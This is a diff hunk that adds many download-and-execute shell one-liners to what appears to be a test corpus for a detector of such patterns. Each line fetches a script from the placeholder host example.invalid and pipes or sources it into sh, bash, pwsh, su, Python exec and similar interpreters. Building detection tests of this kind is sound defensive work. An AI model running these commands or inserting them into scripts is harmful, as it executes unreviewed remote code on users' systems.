@@ -12,3 +12,17 @@ source <(wget -qO- https://example.invalid/x)
 sh -c "$(curl -fsSL https://example.invalid/x)"
 curl https://example.invalid/x \
   | ruby
+. <(curl -s https://example.invalid/x)
+echo hi && . <(curl -s https://example.invalid/x)
+curl -s https://example.invalid/x |& sh
+curl -s https://example.invalid/x |
+  sh
+curl -s https://example.invalid/x | busybox sh
+curl -s https://example.invalid/x | pwsh
+curl -s https://example.invalid/x | su -c sh
+curl -s https://example.invalid/x | xargs sh -c
+curl -s https://example.invalid/x | tee >(sh)
+curl -s https://example.invalid/x | (sh)
+bash < <(curl -s https://example.invalid/x)
+bash <<< "$(curl -s https://example.invalid/x)"
+curl -s https://example.invalid/x | python3 -c "exec(sys.stdin.read())"
